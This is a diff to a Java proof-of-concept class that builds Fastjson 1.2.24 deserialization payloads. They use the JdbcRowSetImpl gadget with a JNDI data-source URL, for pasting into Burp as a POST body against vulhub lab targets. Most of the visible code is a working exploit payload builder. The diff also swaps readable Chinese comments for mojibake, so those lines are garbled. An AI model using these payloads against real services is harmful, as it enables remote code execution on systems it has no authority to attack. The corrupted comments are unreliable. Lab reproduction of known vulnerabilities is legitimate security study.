@@ -1,10 +1,10 @@
-package com.nk7.demo;
+package com.nk7.v1224;
 
 import com.alibaba.fastjson.JSON;
 import com.alibaba.fastjson.parser.Feature;
 import com.alibaba.fastjson.parser.ParserConfig;
 
-public class PocJdbc124 {
+public class Fastjson1224JndiPoc {
 
     private static final String TYPE_JDBC_ROW_SET = "com.sun.rowset.JdbcRowSetImpl";
 
@@ -18,7 +18,7 @@ public class PocJdbc124 {
         deserialize(buildPayloadNestedB(jndiUrl));
     }
 
-    /** 返回值可作 POST body，Burp 粘贴；与带外层 {@code b} 的 {@link #buildPayloadNestedB} 二选一。 */
+    /** 杩斿洖鍊煎彲浣?POST body锛孊urp 绮樿创锛涗笌甯﹀灞?{@code b} 鐨?{@link #buildPayloadNestedB} 浜岄€変竴銆?*/
     public static String buildPayloadFlat(String dataSourceName) {
         return "{"
                 + "\"@type\":\"" + TYPE_JDBC_ROW_SET + "\","
@@ -28,7 +28,7 @@ public class PocJdbc124 {
     }
 
     /**
-     * vulhub / Linux Burp：POST 正文常用 {@code {"b":{...}}}；本方法返回值即该 body（与 Repeater 粘贴 JSON 等价，仅空格换行可不同）。
+     * vulhub / Linux Burp锛歅OST 姝ｆ枃甯哥敤 {@code {"b":{...}}}锛涙湰鏂规硶杩斿洖鍊煎嵆璇?body锛堜笌 Repeater 绮樿创 JSON 绛変环锛屼粎绌烘牸鎹㈣鍙笉鍚岋級銆?
      */
     public static String buildPayloadNestedB(String dataSourceName) {
         String inner = buildPayloadFlat(dataSourceName);
@@ -48,3 +48,4 @@ public class PocJdbc124 {
         return s.replace("\\", "\\\\").replace("\"", "\\\"");
     }
 }
+
